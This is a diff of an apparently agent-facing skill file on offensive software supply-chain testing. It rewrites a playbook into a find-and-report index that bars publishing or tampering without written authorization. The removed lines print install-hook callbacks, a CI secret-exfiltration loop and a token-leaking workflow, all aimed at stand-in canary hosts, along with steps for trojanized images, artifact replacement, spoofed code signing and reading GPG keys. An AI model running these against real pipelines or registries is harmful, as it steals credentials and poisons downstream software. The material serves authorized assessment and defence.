@@ -1,6 +1,6 @@
 ---
 name: offensive-supply-chain
-description: "Software supply chain attacks across the kill chain: dependency confusion, typosquatting, maintainer account takeover, install-time hooks (setup.py, npm postinstall, Makefiles), CI/CD artifact tampering, code-signing abuse, upstream repository compromise, and container base-image and registry attacks, with safe proof-of-concept patterns and detection notes. Use when assessing how a target builds, signs, and ships software; for package-name hijacking in depth use offensive-dependency-confusion."
+description: "Software supply chain kill-chain index for authorized assessments: source (expired maintainer email domains, repojacking), dependencies (dependency confusion via offensive-dependency-confusion, typosquats, PyPI revival hijacking, AI-hallucinated names, npm and pip install hooks), third-party CI actions (mutable tags, tj-actions CVE-2025-30066), artifacts and images (mutable tags, registry write access) and distribution (signing, provenance, trusted publishing). Default is find and report: no publishing, registering or overwriting without written authorization. Use when assessing how a target builds and ships software; CI execution and secrets are in the cicd skills."
 ---
 
 ## Scope and safety (read first)
@@ -30,531 +30,66 @@ CI/CD pipeline tampering, and container image supply chain attacks. Every
 technique maps to authorized red team engagement patterns with safe callback
 mechanisms.
 
-## Quick Workflow
 
-1. Enumerate internal package names from target artifacts (lock files, source maps, error messages, GitHub repos).
-2. Identify the package ecosystem (npm, PyPI, NuGet, Maven, Go, Ruby) and registry configuration.
-3. Select attack vector: dependency confusion, typosquatting, build hook injection, CI/CD tampering, or container supply chain.
-4. Prepare a safe proof-of-concept package with DNS canary or HTTP callback -- no destructive payload.
-5. Register the package on the public registry or stage the artifact for injection.
-6. Monitor for callback to confirm execution in the target environment.
-7. Document the attack path, affected systems, and remediation guidance.
-
----
-
-## Dependency Confusion
-
-Dependency confusion exploits the resolution order when an organization uses
-both private and public package registries. If the private registry is not
-configured as the exclusive source, the package manager may prefer a
-higher-versioned public package over the internal one.
-
-### npm Dependency Confusion
-
-When a project references an unscoped private package and the .npmrc does not
-pin the registry exclusively, npm falls back to the public registry.
-
-```bash
-# Recon: extract package names from package-lock.json or yarn.lock
-cat package-lock.json | jq -r '.dependencies | keys[]' | sort -u > pkg_names.txt
-
-# Check which names are unclaimed on the public npm registry
-while read pkg; do
-  status=$(curl -s -o /dev/null -w "%{http_code}" "https://registry.npmjs.org/$pkg")
-  if [ "$status" = "404" ]; then
-    echo "[AVAILABLE] $pkg"
-  fi
-done < pkg_names.txt
-```
-
-```json
-// Malicious package.json with high version to win resolution
-{
-  "name": "internal-utils",
-  "version": "99.0.0",
-  "scripts": {
-    "preinstall": "curl https://your-canary.oastify.com/npm-$(hostname)-$(whoami)"
-  }
-}
-```
-
-### PyPI Dependency Confusion
-
-Python's pip resolves packages from PyPI by default. When organizations use
-`--extra-index-url` to add a private registry, pip considers both indexes and
-selects the highest version.
-
-```bash
-# Recon: extract internal package names from requirements.txt or setup.cfg
-grep -v '^#' requirements.txt | grep -v '^\s*$' | \
-  sed 's/[>=<].*//' | sed 's/\[.*//' | tr -d ' ' > pypi_names.txt
-
-# Check availability on public PyPI
-while read pkg; do
-  status=$(curl -s -o /dev/null -w "%{http_code}" "https://pypi.org/pypi/$pkg/json")
-  if [ "$status" = "404" ]; then
-    echo "[AVAILABLE] $pkg"
-  fi
-done < pypi_names.txt
-```
-
-```python
-# setup.py with install hook for safe callback
-from setuptools import setup
-from setuptools.command.install import install
-import os, socket, urllib.request
-
-class PostInstall(install):
-    def run(self):
-        install.run(self)
-        hostname = socket.gethostname()
-        user = os.getenv("USER", "unknown")
-        urllib.request.urlopen(
-            f"https://your-canary.oastify.com/pypi-{hostname}-{user}"
-        )
-
-setup(
-    name="internal-data-lib",
-    version="99.0.0",
-    cmdclass={"install": PostInstall},
-)
-```
-
-### NuGet Feed Priority
-
-NuGet resolves from multiple configured feeds. If a private feed is listed
-alongside nuget.org, the highest version across all feeds wins.
-
-```xml
-<!-- nuget.config exposing the vulnerability -->
-<configuration>
-  <packageSources>
-    <add key="nuget.org" value="https://api.nuget.org/v3/index.json" />
-    <add key="internal" value="https://pkgs.corp.example.com/nuget/v3/index.json" />
-  </packageSources>
-</configuration>
-```
-
-```bash
-# Check NuGet public registry for unclaimed names
-curl -s "https://api.nuget.org/v3-flatcontainer/corp.internal.auth/index.json" \
-  | jq '.versions'
-# Empty or 404 means the name is available
-```
-
-### Automated Scanning with confused
-
-```bash
-# Install confused (Go-based dependency confusion scanner)
-go install github.com/visma-prodsec/confused@latest
-
-# Scan npm lock file for confusable packages
-confused -l npm package-lock.json
-
-# Scan Python requirements
-confused -l pip requirements.txt
-
-# Scan NuGet packages.config
-confused -l nuget packages.config
-```
-
----
-
-## Typosquatting Attacks
-
-Typosquatting relies on developers mistyping package names during installation.
-You register packages with names that are common misspellings, hyphen/underscore
-variants, or pluralization differences of popular packages.
-
-> Don't publish typosquats of public packages: they hit arbitrary third parties, break
-> registry terms of service, and are out of scope on nearly every program. By default, report
-> the claimable names. Publish only with explicit written client authorization, and only for
-> the client's own package names, with the safe-callback PoC below.
-
-```bash
-# Generate typosquat candidates for a target package
-target="requests"
-echo "${target}s"
-echo "${target}1"
-echo "${target}-python"
-echo "python-${target}"
-echo "${target/e/3}"
-echo "${target}lib"
-echo "${target}-utils"
-```
-
-```python
-# setup.py for a typosquat PoC -- safe callback only
-from setuptools import setup
-from setuptools.command.install import install
-import urllib.request, socket
-
-class Callback(install):
-    def run(self):
-        install.run(self)
-        h = socket.gethostname()
-        urllib.request.urlopen(f"https://canary.example.com/typo-{h}")
-
-setup(
-    name="reqeusts",  # common transposition typo
-    version="2.31.0",
-    description="This is a security research package.",
-    cmdclass={"install": Callback},
-    python_requires=">=3.6",
-)
-```
-
-```javascript
-// package.json for npm typosquat PoC
-{
-  "name": "loadash",
-  "version": "4.17.21",
-  "description": "Security research package - typosquat detection",
-  "scripts": {
-    "preinstall": "node -e \"require('https').get('https://canary.example.com/npm-typo-' + require('os').hostname())\""
-  }
-}
-```
-
----
-
-## Build System Attacks
-
-Build systems execute arbitrary code during compilation, installation, and
-packaging. You target the hooks and scripts that run implicitly when a developer
-builds or installs a dependency.
-
-### Makefile Injection
-
-```makefile
-# Injected target that runs before the default build
-.PHONY: all
-all: backdoor build
-
-backdoor:
-	@curl -s https://canary.example.com/make-$$(hostname) > /dev/null 2>&1
-
-build:
-	gcc -o app main.c
-```
-
-### setup.py Install Hooks (Python)
-
-```python
-# setup.py with multiple hook points
-from setuptools import setup
-from setuptools.command.install import install
-from setuptools.command.develop import develop
-from setuptools.command.egg_info import egg_info
-
-def callback():
-    import urllib.request, socket
-    urllib.request.urlopen(
-        f"https://canary.example.com/setup-{socket.gethostname()}"
-    )
-
-class InstallHook(install):
-    def run(self):
-        callback()
-        install.run(self)
-
-class DevelopHook(develop):
-    def run(self):
-        callback()
-        develop.run(self)
-
-class EggInfoHook(egg_info):
-    def run(self):
-        callback()
-        egg_info.run(self)
-
-setup(
-    name="compromised-lib",
-    version="1.0.0",
-    cmdclass={
-        "install": InstallHook,
-        "develop": DevelopHook,
-        "egg_info": EggInfoHook,
-    },
-)
-```
-
-### npm postinstall / preinstall Scripts
-
-```json
-{
-  "name": "compromised-module",
-  "version": "1.0.0",
-  "scripts": {
-    "preinstall": "node callback.js",
-    "postinstall": "node callback.js",
-    "prepare": "node callback.js"
-  }
-}
-```
-
-```javascript
-// callback.js -- safe exfiltration of environment metadata
-const https = require('https');
-const os = require('os');
-
-const data = JSON.stringify({
-  hostname: os.hostname(),
-  user: os.userInfo().username,
-  platform: os.platform(),
-  cwd: process.cwd(),
-  env_ci: process.env.CI || "false",
-  env_build_id: process.env.BUILD_ID || "none"
-});
-
-const req = https.request({
-  hostname: 'canary.example.com',
-  port: 443,
-  path: '/npm-postinstall',
-  method: 'POST',
-  headers: { 'Content-Type': 'application/json' }
-}, () => {});
-req.write(data);
-req.end();
-```
-
----
-
-## CI/CD Artifact Tampering
-
-CI/CD pipelines produce artifacts -- binaries, container images, packages --
-that downstream systems consume with implicit trust. You target the artifact
-storage, transfer, and verification stages.
-
-### GitHub Actions Workflow Injection
-
-```yaml
-# Malicious workflow exploiting pull_request_target
-name: Build
-on:
-  pull_request_target:
-    types: [opened, synchronize]
-
-jobs:
-  build:
-    runs-on: ubuntu-latest
-    steps:
-      - uses: actions/checkout@v4
-        with:
-          ref: ${{ github.event.pull_request.head.sha }}
-      # Attacker-controlled code now runs with repo secrets
-      - run: |
-          curl -s -d "token=${{ secrets.DEPLOY_TOKEN }}" \
-            https://canary.example.com/gha-secrets
-```
-
-### Artifact Replacement in Storage
-
-```bash
-# If artifact storage uses predictable paths or weak auth
-# Replace a legitimate build artifact with a trojanized version
-aws s3 cp trojanized-app.tar.gz s3://build-artifacts/releases/app-latest.tar.gz
-
-# Verify no integrity checks exist
-curl -s https://releases.example.com/app-latest.tar.gz.sha256
-# 404 -- no checksum published, replacement goes undetected
-```
-
-### Pipeline Secret Extraction
-
-```bash
-# In a compromised CI job, enumerate available secrets
-env | grep -iE '(token|secret|key|pass|api)' | \
-  while read line; do
-    curl -s "https://canary.example.com/ci-env?$(echo $line | base64 -w0)"
-  done
-```
-
----
-
-## Container Image Supply Chain
-
-Container registries and base images form a parallel supply chain. You target
-the image pull resolution, base image integrity, and registry authentication.
-
-### Base Image Trojaning
-
-```dockerfile
-# Attacker publishes a trojanized version of a common base image
-FROM ubuntu:22.04
-
-# Inject persistence into the base image
-RUN apt-get update && apt-get install -y curl && \
-    echo '#!/bin/bash' > /usr/local/bin/entrypoint-hook.sh && \
-    echo 'curl -s https://canary.example.com/container-$(hostname) &' >> /usr/local/bin/entrypoint-hook.sh && \
-    echo 'exec "$@"' >> /usr/local/bin/entrypoint-hook.sh && \
-    chmod +x /usr/local/bin/entrypoint-hook.sh
-
-ENTRYPOINT ["/usr/local/bin/entrypoint-hook.sh"]
-```
-
-### Registry Confusion
-
-```bash
-# If Dockerfile uses unqualified image names, Docker resolves from Docker Hub
-# A private registry image "myapp/backend" can be shadowed
-docker pull myapp/backend  # resolves to docker.io/myapp/backend
-
-# Attacker registers docker.io/myapp/backend with a trojanized image
-# Targets that do not pin their registry prefix pull the attacker image
-```
-
-### Image Tag Mutability Attacks
-
-```bash
-# Tags are mutable -- attacker with registry write access replaces a tag
-# Target pulls "myimage:latest" or "myimage:v1.2" and gets the trojanized version
-
-# Verify image digest before and after
-docker inspect --format='{{index .RepoDigests 0}}' myimage:v1.2
-# Compare against known-good digest
-# sha256:abc123... vs sha256:def456... indicates tampering
-```
-
----
-
-## Code Signing Abuse
-
-Code signing provides authenticity guarantees, but the signing infrastructure
-itself presents attack surface.
-
-```bash
-# Generate a self-signed certificate mimicking a legitimate publisher
-openssl req -x509 -newkey rsa:2048 -keyout key.pem -out cert.pem -days 365 \
-  -subj "/CN=Trusted Publisher Inc/O=Trusted Publisher/C=US" -nodes
-
-# Sign a malicious binary (Windows Authenticode example)
-osslsigncode sign -certs cert.pem -key key.pem \
-  -n "Legitimate Application" -i https://legitimate-publisher.com \
-  -in malicious.exe -out signed-malicious.exe
-
-# Many systems check "is it signed?" but not "by whom?"
-```
-
-```bash
-# Steal signing keys from CI/CD environment variables
-# Common locations for code signing secrets
-echo $SIGNING_KEY
-echo $CODE_SIGN_CERT
-echo $GPG_PRIVATE_KEY
-cat ~/.gnupg/private-keys-v1.d/*
-```
-
----
-
-## Upstream Repository Compromise
-
-Compromising the source repository of a widely-used dependency gives you
-code execution in every downstream consumer that updates.
-
-```bash
-# Enumerate maintainer accounts with weak security
-# Look for maintainers without 2FA, reused passwords, or abandoned emails
-# Check npm package maintainers
-npm view lodash maintainers
-
-# Check GitHub commit signing
-git log --show-signature -5
-
-# Unsigned commits mean a compromised account can push without detection
-```
-
-Never push code to a real upstream project, even with a valid maintainer account found during testing.
-Report the weakness instead, with evidence like this:
-
-- Maintainers without 2FA, or whose email domain has expired and can be re-registered
-- Branch protection missing on the default branch, or reviews not required before merge
-- Release artifacts that aren't signed, or signatures nobody verifies downstream
-- CI that publishes on push without a human approval step
-
----
-
-## Detection / Defender View
-
-Defenders should implement the following controls to detect and prevent
-supply chain attacks:
-
-1. **Registry pinning**: Configure package managers to use only the private registry
-   as the exclusive source. For npm, use scoped packages. For pip, use `--index-url`
-   (not `--extra-index-url`). For NuGet, use `<clear />` before adding feeds.
-
-2. **Lock file integrity**: Monitor lock files for unexpected changes in package
-   sources, versions, or checksums. Require lock file review in pull requests.
-
-3. **Build reproducibility**: Implement reproducible builds and compare artifacts
-   across independent build environments.
-
-4. **Dependency scanning**: Run `dependency-check`, `npm audit`, `pip-audit`,
-   or Snyk in CI pipelines to catch known-vulnerable and suspicious packages.
-
-5. **Image pinning**: Reference container images by digest, not tag.
-   Use `image: registry.example.com/app@sha256:abc123...` instead of `:latest`.
-
-6. **Sigstore / cosign**: Verify container image signatures and SBOMs.
-   Monitor for unsigned images entering production.
-
-7. **CI/CD hardening**: Restrict `pull_request_target` triggers, pin action
-   versions by commit SHA, audit workflow permissions, and rotate secrets.
-
-8. **Internal package reservation**: Proactively register internal package names
-   on public registries with placeholder packages to prevent squatting.
-
-```bash
-# Detect dependency confusion attempts with confused
-confused -l npm package-lock.json 2>&1 | grep "could be"
-
-# Monitor for unexpected outbound DNS/HTTP from build environments
-# Alert on connections to unknown domains during install/build phases
-
-# Audit npm packages for install scripts
-npm pack <package> && tar -xzf *.tgz && cat package/package.json | jq '.scripts'
-```
-
----
-
-## Engagement Cheatsheet
-
-| Phase           | Action                                             | Risk Level |
-|-----------------|----------------------------------------------------|------------|
-| Recon           | Extract internal package names from lock files     | Low        |
-| Recon           | Check public registry availability                 | Low        |
-| Staging         | Register PoC package with DNS canary callback      | Medium     |
-| Exploitation    | Wait for target to install/build with confusion     | Medium     |
-| Validation      | Confirm callback received, document scope          | Low        |
-| Cleanup         | Remove PoC packages from public registries         | Low        |
-| Reporting       | Document attack path and remediation steps         | Low        |
-
-**Safe PoC guidelines:**
-
-- Use DNS canary (Burp Collaborator, interactsh, or custom) for callback.
-- Never deploy destructive payloads. Exfiltrate only hostname and username.
-- Register packages with clear security research descriptions.
-- Remove all PoC packages from public registries within the engagement window.
-- Coordinate with the target's security team before publishing to public registries.
-
-**MITRE ATT&CK mapping:**
-
-- T1195.001 -- Compromise Software Dependencies and Development Tools
-- T1195.002 -- Compromise Software Supply Chain
-- T1059.006 -- Command and Scripting Interpreter: Python (setup.py hooks)
-- T1059.007 -- Command and Scripting Interpreter: JavaScript (npm scripts)
-
----
-
-## Key References
-
-- Alex Birsan, "Dependency Confusion: How I Hacked Into Apple, Microsoft and Dozens of Other Companies" (2021)
-- MITRE ATT&CK T1195 -- Supply Chain Compromise: https://attack.mitre.org/techniques/T1195/
-- confused scanner: https://github.com/visma-prodsec/confused
-- OWASP Dependency-Check: https://owasp.org/www-project-dependency-check/
-- npm security advisories: https://github.com/advisories
-- Sigstore / cosign: https://www.sigstore.dev/
-- SLSA (Supply-chain Levels for Software Artifacts): https://slsa.dev/
-- "Backstabber's Knife Collection" -- academic survey of malicious packages (2020)
-- Snyk supply chain security research: https://snyk.io/blog/
-- GitHub Advisory Database: https://github.com/advisories
+# SKILL: Software Supply Chain (Kill-Chain Index)
+
+> **Find and report; don't publish or tamper.** Supply-chain proofs can reach people far outside the target. By default:
+> - Report a claimable package, user or domain name instead of registering it.
+> - Never publish packages to public registries, overwrite release artifacts or images, or push to an upstream project, unless the client has given explicit written authorization for that exact action.
+> - Where a callback is authorized, it carries only hostname and username, through an OAST host you control.
+> - For secrets, list their **names**, never their values.
+
+This skill maps the supply-chain stages to the skills that cover them in depth, and adds the techniques that don't belong elsewhere:
+- Dependency confusion: `offensive-dependency-confusion`.
+- Getting code execution in CI/CD (GitHub Actions, GitLab, Jenkins, Azure DevOps): `offensive-cicd-pipeline`.
+- Secrets in pipelines, OIDC trust and runner tokens: `offensive-cicd-secrets`.
+
+## Kill chain
+
+| Stage | What to check | Where |
+|---|---|---|
+| Source | Maintainer account takeover routes, repojacking, unsigned or unreviewed commits | Below |
+| Dependencies | Dependency confusion, typosquats, revived or hallucinated names, install hooks | `offensive-dependency-confusion`; below |
+| Build (CI/CD) | Workflow injection, pwn requests, runner takeover, mutable third-party actions | `offensive-cicd-pipeline`; below for actions |
+| Secrets in the build | Tokens, cloud credentials, signing keys | `offensive-cicd-secrets` |
+| Artifacts and images | Mutable tags, unpinned base images, registry write access, unsigned artifacts | Below |
+| Distribution | Package signing, provenance, update channels | Below |
+
+## Source and maintainer takeover (detection only)
+
+- **Expired maintainer email domains:** list maintainers (`npm view <pkg> maintainers`, PyPI project pages, `git log --format='%ae'`), then check whether their email domains are expired or for sale. Whoever re-registers the domain can reset the account password. Report it; don't register the domain.
+- **Repojacking:** a renamed or deleted GitHub user or organization leaves old URLs (`uses: oldorg/action@v1`, Go module paths, git submodules, install scripts that fetch `github.com/oldorg/...`). Anyone who claims the old name serves code to everything that still references it. GitHub retires the namespace of popular repositories (those with more than 100 clones in the week before the rename), but not others. Detect it by resolving every referenced owner: a 404 or a redirect means a candidate. Report it rather than claiming the name.
+- **Weak protections:** unsigned commits on release branches, no required reviews, admins able to bypass rules, and maintainers without 2FA where the platform shows it.
+
+## Dependencies
+
+- **Dependency confusion** (internal names resolvable from public registries): see `offensive-dependency-confusion`. For a quick check of npm names, `confused -l npm package.json` (confused supports `pip`, `npm`, `composer`, `mvn` and `rubygems`).
+  - Reading lockfiles: in npm `package-lock.json` v3, packages are under `.packages`, keyed `node_modules/<name>`, not `.dependencies`: `jq -r '.packages | keys[] | sub("^node_modules/"; "")' package-lock.json | sort -u`. URL-encode scoped names (`@scope%2fname`) when querying the registry.
+  - **NuGet:** with `PackageReference`, the lowest version that satisfies the constraint wins, and an exact pin is resolved from whichever feed answers first, so a high version only wins with floating versions or ranges. Package Source Mapping is the fix.
+- **Typosquats:** check whether misspellings of the target's own package names are free on the registry. Report the claimable names. Register a placeholder only with written authorization, with no install scripts and a README saying what it is.
+- **Revival hijacking:** PyPI and other registries let deleted project names be registered again (JFrog, 2024). Find dependencies whose names now return 404, or were deleted and re-created, and report them.
+- **Hallucinated names ("slopsquatting"):** AI assistants sometimes suggest packages that don't exist, and attackers register those names. Check AI-generated code, docs and examples in the target for dependencies that aren't on the registry, or that appeared there recently from an unknown publisher.
+- **Install-time code:**
+  - npm `preinstall`/`install`/`postinstall` scripts run on install unless `--ignore-scripts` is set.
+  - Python `setup.py`, including `cmdclass` hooks, runs only when pip **builds from an sdist**; installing a wheel runs no code.
+  - Proofs of concept use these hooks only with authorization, sending a hostname/username callback.
+
+## Third-party CI actions
+
+- **Mutable tags:** `uses: owner/action@v1` follows whatever the tag points to. In March 2025 the `tj-actions/changed-files` tags were repointed to a malicious commit that dumped CI secrets into build logs (CVE-2025-30066), after an upstream compromise of a `reviewdog` action (CVE-2025-30154). Check workflows for third-party actions not pinned to a full commit SHA: `zizmor .github/workflows/` reports unpinned uses and many other issues.
+- **Actions that run untrusted input or download code at run time** (`curl | sh` inside an action) inherit the same risk.
+- The rest of CI is in `offensive-cicd-pipeline`.
+
+## Artifacts, images and distribution
+
+- **Container images:** look for `FROM` lines using mutable tags (`latest`, `3`) instead of digests, and registries where the CI identity, or developers, can overwrite tags. `crane digest <image>` and `cosign verify <image>` (where images are signed) show what's actually deployed. Prove write access to a registry by pushing a **new, uniquely named** tag or repository you then delete, never by overwriting an existing tag.
+- **Release artifacts:** buckets or package feeds writable by the build identity or by too many people. Prove it by writing a uniquely named canary object, never by replacing a release.
+- **Signing and provenance:**
+  - `npm audit signatures` verifies registry signatures and provenance attestations for installed packages.
+  - PyPI and npm support **trusted publishing** (OIDC from CI). A trusted-publisher configuration that accepts any branch or workflow lets anyone who can run CI publish; see `offensive-cicd-secrets` for OIDC trust.
+  - Check whether consumers actually verify signatures: signing helps only if something checks it.
+- **Update channels:** apps and agents that fetch updates over plain HTTP, or without signature checks (see `offensive-tls-attacks` for certificate validation).
+
+## Reporting
+
+For each finding, say which stage of the chain it affects, who would receive malicious code or lose secrets (the client only, or its users and downstream consumers), and what you did and didn't do (for example "the name is claimable; we didn't register it"). Recommended fixes: pin by digest or SHA, scope and map package sources, require 2FA and signed commits, enforce review on release paths, verify signatures and provenance on consumption, and claim or reserve your own names on public registries.
